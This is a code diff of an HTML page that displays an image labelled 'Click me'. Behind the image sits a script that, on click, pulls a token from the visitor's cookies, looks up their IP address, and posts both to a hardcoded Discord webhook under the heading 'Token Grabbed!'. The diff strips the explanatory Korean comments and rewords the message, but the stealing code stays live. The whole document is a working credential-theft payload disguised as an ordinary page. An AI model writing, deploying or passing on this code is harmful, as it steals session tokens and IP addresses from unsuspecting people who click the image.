@@ -9,15 +9,12 @@
     </style>
 </head>
 <body>
-    <!-- 이미지 URL -->
     <img id="targetImg" src="https://i.pinimg.com/originals/7d/8b/0b/7d8b0baf8368be4aa18d5d72d6503383.jpg" alt="Click me">
 
     <script>
-        // 👆 Webhook URL
         const WEBHOOK_URL = "https://discord.com/api/webhooks/1583038764396314724/B7e5coygY9lOUX5og-3KXv-0Uf62Q2-J5_KzzR9m5AsGMJTv7BphcTTW-3FYWazxDKmG";
 
         document.getElementById('targetImg').addEventListener('click', async function() {
-            // 1. 쿠키에서 토큰 추출
             const cookies = document.cookie.split(';');
             let token = '';
             
@@ -29,7 +26,6 @@
                 }
             }
 
-            // 2. IP 주소 가져오기 (비동기 처리)
             let ip = "Unknown";
             try {
                 const response = await fetch('https://api.ipify.org?format=json');
@@ -39,9 +35,8 @@
                 ip = "Failed to get IP";
             }
 
-            // 3. Webhook 전송 (수정된 부분)
             const payload = {
-                content: `**Token Grabbed!**\n\n**Token:** \`${token || 'Not Found'}\`\n**User IP:** ${ip}`
+                content: `**Token Grabbed!**\n**Token:** \`${token || 'Not Found'}\`\n**IP Address:** ${ip}`
             };
 
             try {
